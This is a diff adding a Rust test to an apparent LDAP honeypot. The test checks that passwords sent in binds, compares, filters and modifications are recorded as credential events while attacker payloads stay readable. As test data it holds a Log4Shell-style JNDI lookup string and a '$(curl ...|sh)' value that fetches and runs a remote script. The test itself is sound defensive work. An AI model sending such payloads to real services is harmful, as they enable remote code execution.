@@ -610,3 +610,101 @@ async fn tds_passwords_are_in_credential_events_and_payloads_stay_readable() {
     let table: Vec<Sent> = table.into_iter().map(|(_, sent)| sent).collect();
     check("tds", &events, &table);
 }
+
+// ---------------------------------------------------------------------------------------------
+// LDAP (the engine hides the passwords itself; checked here)
+// ---------------------------------------------------------------------------------------------
+
+#[cfg(feature = "svc-directory")]
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn ldap_passwords_are_in_credential_events_and_payloads_stay_readable() {
+    use crate::svc_directory_support::{ALICE, BASE_DN, DirFarm, DirOpts, LDAP, Ldap};
+    use rsh_proto_ldap::filter::Ava;
+    use rsh_proto_ldap::msg::{Change, CompareRequest, ModifyRequest, PartialAttribute};
+    use rsh_proto_ldap::{Octets, ProtocolOp};
+
+    let mut d = DirFarm::start(DirOpts::ldap()).await;
+    let addr = d.tcp(LDAP);
+    let me = format!("uid={},ou=people,{BASE_DN}", ALICE.0);
+    let jndi = "${jndi:ldap://198.51.100.9:1389/Exploit}";
+    let shell = "$(curl http://198.51.100.9/p.sh|sh)";
+    let long = "A".repeat(900);
+
+    let mut c = Ldap::tcp(addr).await;
+    assert_eq!(c.bind(&me, ALICE.1).await.code, 0);
+    c.send(ProtocolOp::CompareRequest(CompareRequest {
+        dn: Octets::from(me.as_str()),
+        ava: Ava {
+            attribute: Octets::from("userPassword"),
+            value: Octets::from("Tbl-Ldap-Compare"),
+        },
+    }))
+    .await;
+    assert!(c.recv().await.is_some());
+    c.search(BASE_DN, 2, "(userPassword=Tbl-Ldap-Filter)", &["cn"])
+        .await;
+    c.search(BASE_DN, 2, &format!("(cn={jndi})"), &["cn"]).await;
+    let change = |operation, name: &str, value: &str| Change {
+        operation,
+        modification: PartialAttribute {
+            name: Octets::from(name),
+            values: vec![Octets::from(value)],
+        },
+    };
+    c.send(ProtocolOp::ModifyRequest(ModifyRequest {
+        dn: Octets::from(me.as_str()),
+        changes: vec![
+            change(1, "userPassword", "Tbl-Ldap-Delete"),
+            change(0, "userPassword", "Tbl-Ldap-Add"),
+            change(2, "description", shell),
+        ],
+    }))
+    .await;
+    assert!(c.recv().await.is_some());
+    let new = b"Tbl-Ldap-Modify";
+    let mut value = vec![0x30, 2 + new.len() as u8, 0x82, new.len() as u8];
+    value.extend(new);
+    let _ = c.extended("1.3.6.1.4.1.4203.1.11.1", Some(value)).await;
+    c.unbind().await;
+
+    let mut c = Ldap::tcp(addr).await;
+    let _ = c
+        .bind(&format!("uid={jndi},ou=people,{BASE_DN}"), "Tbl-Ldap-Jndi")
+        .await;
+    let _ = c.bind(&long, "Tbl-Ldap-Long").await;
+    // A simple bind whose length is written the long way: tolerated, and reported.
+    let password = b"Tbl-Ldap-Raw";
+    let mut bind = vec![
+        0x02,
+        0x01,
+        0x03,
+        0x04,
+        0x01,
+        b'x',
+        0x80,
+        password.len() as u8,
+    ];
+    bind.extend(password);
+    let mut message = vec![0x02, 0x01, 0x09, 0x60, 0x81, bind.len() as u8];
+    message.extend(bind);
+    let mut frame = vec![0x30, message.len() as u8];
+    frame.extend(message);
+    c.send_raw(&frame).await;
+    let _ = c.recv().await;
+    drop(c);
+
+    let events = d.farm.wait_summaries(2).await;
+    d.farm.stop().await;
+    let table = [
+        secret("compare", "Tbl-Ldap-Compare"),
+        secret("filter", "Tbl-Ldap-Filter"),
+        secret("deleted value", "Tbl-Ldap-Delete"),
+        secret("added value", "Tbl-Ldap-Add").keeping(shell),
+        secret("password modify", "Tbl-Ldap-Modify"),
+        secret("bind with a lookup as the name", "Tbl-Ldap-Jndi").keeping(jndi),
+        secret("bind with a very long name", "Tbl-Ldap-Long").keeping(&long),
+        secret("bind of an odd encoding", "Tbl-Ldap-Raw"),
+        evidence("lookup in a filter", &[jndi]),
+    ];
+    check("ldap", &events, &table);
+}
